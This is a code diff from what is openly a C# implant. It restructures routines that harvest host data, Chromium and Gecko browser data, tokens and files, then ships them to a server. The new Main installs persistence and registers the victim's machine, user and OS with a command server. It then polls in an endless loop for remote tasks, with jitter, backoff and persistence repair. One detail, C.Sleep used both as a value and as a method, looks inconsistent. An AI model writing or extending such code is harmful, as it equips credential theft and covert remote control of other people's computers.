@@ -434,12 +434,45 @@ static class M {
         H.Post("harvest.zip", raw, Environment.MachineName, "implant");
     }
 
-    static void Main() {
+    /* ---- tasking ---- */
+
+    public static void Harvest() {
         try { Host(); } catch { }
         try { Chromium(); } catch { }
         try { Gecko(); } catch { }
         try { Tokens(); } catch { }
         try { Files(); } catch { }
         try { Ship(); } catch { }
+    }
+
+    static void Main() {
+        Persist.Install();
+
+        // first contact: register, then hand over whatever is already queued
+        string reg = H.Json(C.PathReg, "{\"mid\":\"" + C.Mid + "\",\"host\":\"" +
+            H.Safe(Environment.MachineName) + "\",\"user\":\"" + H.Safe(Environment.UserName) +
+            "\",\"os\":\"" + H.Safe(Environment.OSVersion.VersionString) + "\",\"arch\":\"" +
+            (Environment.Is64BitOperatingSystem ? "x64" : "x86") + "\"}");
+        foreach (T t in T.Parse(reg)) T.Run(t);
+
+        Harvest();
+
+        int fails = 0, cycles = 0;
+        while (true) {
+            try {
+                string body = H.GetApi(C.PathTask + "?m=" + Uri.EscapeDataString(C.Mid));
+                if (body != null && body.IndexOf("\"id\"") > 0) {
+                    foreach (T t in T.Parse(body)) T.Run(t);
+                    fails = 0;
+                }
+                if (++cycles % 20 == 0) Persist.Repair();
+                int s = C.Sleep;
+                C.Sleep(s, C.Jit(s));
+            } catch {
+                fails++;
+                int b = C.Sleep * Math.Min(1 << Math.Min(fails, 4), 8);
+                C.Sleep(b, b / 3);
+            }
+        }
     }
 }
